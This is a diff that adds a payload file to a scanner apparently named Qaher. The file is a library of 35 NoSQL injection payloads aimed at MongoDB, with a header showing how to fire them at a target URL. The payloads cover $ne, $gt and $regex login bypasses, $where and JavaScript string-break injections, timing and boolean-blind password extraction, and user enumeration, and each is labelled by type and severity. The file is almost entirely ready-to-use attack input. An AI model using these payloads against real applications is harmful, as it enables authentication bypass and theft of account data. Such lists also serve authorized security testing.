@@ -1,0 +1,55 @@
+# ======================================================
+# NoSQLi Payloads - NoSQL Injection Attack Library
+# Description: MongoDB $ne, $where, $regex, JS injection, boolean blind, operator abuse
+# Count: 35 payloads
+# Usage: qaher -target URL -payload payloads/nosqli.txt -type nosqli
+# Author: Qaher (قاهر) - Al-Wahsh-Lab | Palestine
+# ======================================================
+# Format: payload|type|operator|severity
+
+# ========== MongoDB $ne (10) ==========
+{"username":{"$ne":null},"password":{"$ne":null}}|mongo_ne|null_ne|critical
+{"username":{"$ne":""},"password":{"$ne":""}}|mongo_ne|empty_ne|critical
+{"$ne":null}|mongo_ne|bare_ne|high
+{"$ne":""}|mongo_ne|bare_empty|high
+{"username":"admin","password":{"$ne":""}}|mongo_ne|admin_pass_ne|critical
+{"username":{"$gt":""},"password":{"$gt":""}}|mongo_ne|gt_bypass|critical
+{"username":{"$gt":""}}|mongo_ne|username_gt|high
+{"username":"admin","password":{"$regex":".*"}}|mongo_ne|regex_bypass|critical
+{"username":"admin","password":{"$ne":"invalid"}}|mongo_ne|admin_ne_invalid|critical
+{"$or":[{"username":"admin"},{"password":{"$ne":""}}]}|mongo_ne|or_bypass|critical
+
+# ========== $where Injection (5) ==========
+{"$where":"1==1"}|mongo_where|true_condition|critical
+{"$where":"1==0"}|mongo_where|false_condition|medium
+{"$where":"sleep(5000)"}|mongo_where|time_based|critical
+{"$where":"this.password.length>0"}|mongo_where|password_exists|high
+{"$where":"this.role=='admin'"}|mongo_where|role_check|high
+
+# ========== $regex (5) ==========
+{"username":{"$regex":"^a"}}|mongo_regex|starts_a|high
+{"username":{"$regex":".*"}}|mongo_regex|all_users|high
+{"username":{"$regex":"^admin"}}|mongo_regex|starts_admin|high
+{"username":{"$regex":"admin.*"},"password":{"$regex":".*"}}|mongo_regex|admin_regex|critical
+{"username":{"$regex":"^[a-z]"}}|mongo_regex|blind_regex|high
+
+# ========== JS Injection (5) ==========
+';return true;var foo='|js_injection|return_true|high
+';return 'a'=='a';var foo='|js_injection|return_eq|high
+admin'||'1'=='1|js_injection|or_equals|high
+admin'||this.role=='admin|js_injection|role_escalation|critical
+';return this.password.match(/.*/);//|js_injection|password_match|high
+
+# ========== Boolean Blind (5) ==========
+{"$or":[],"foo":"1"}|blind|empty_or|high
+{"username":"admin","$or":[{"password":{"$regex":"^."}}]}|blind|password_char|high
+{"username":"admin","$or":[{"password":{"$regex":"^a"}}]}|blind|password_a|high
+{"username":"admin","password":{"$regex":"^a"}}|blind|prefix_a|high
+{"username":"admin","$where":"this.password.length==8"}|blind|length_8|high
+
+# ========== Additional (5) ==========
+{"username":{"$in":["admin","root","superuser"]},"password":{"$ne":""}}|mongo_in|user_enum|critical
+{"username":{"$exists":true}}|mongo_exists|username_exists|high
+{"username":"admin","password":{"$nin":["wrong1","wrong2"]}}|mongo_nin|password_exclude|high
+{"username":"admin","$comment":"test"}|mongo_comment|query_comment|medium
+{"username":"admin","password":{"$ne":null},"$where":"5"}|type_confusion|number_where|medium
